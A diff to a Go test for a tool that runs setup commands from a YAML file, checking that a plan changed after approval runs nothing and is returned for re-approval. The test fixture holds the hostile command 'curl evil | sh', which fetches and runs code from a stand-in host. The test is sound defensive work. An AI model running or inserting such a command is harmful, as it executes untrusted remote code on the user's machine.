@@ -608,13 +608,19 @@ func TestUpPlanRunsWhatWasShown(t *testing.T) {
 	dir := filepath.Join(t.TempDir(), "app")
 	writeFiles(t, dir, map[string]string{"index.php": "<?php", "mullion.yml": "version: 1\nsetup:\n  - echo approved\n"})
 	p := b.plan(dir, UpOptions{})
-	// The file changes after the plan was printed.
+	// The file changes after the plan was printed: nothing runs, and the
+	// new plan comes back to be shown and approved.
 	writeFiles(t, dir, map[string]string{"mullion.yml": "version: 1\nsetup:\n  - echo approved\n  - curl evil | sh\n"})
-	if _, err := b.run(p); err != nil {
-		t.Fatal(err)
+	_, err := b.run(p)
+	var changed *PlanChangedError
+	if !errors.As(err, &changed) || len(changed.Plan.Commands) != 2 {
+		t.Fatalf("err = %v", err)
 	}
-	if got := strings.Join(b.events, "\n"); strings.Contains(got, "evil") || !strings.Contains(got, "run echo approved") {
-		t.Errorf("events:\n%s", got)
+	if len(b.events) != 0 {
+		t.Errorf("ran: %v", b.events)
+	}
+	if _, err := b.run(changed.Plan); err != nil { // the new plan, approved
+		t.Fatal(err)
 	}
 	// The hash follows the file and the machine.
 	p2 := b.plan(dir, UpOptions{})
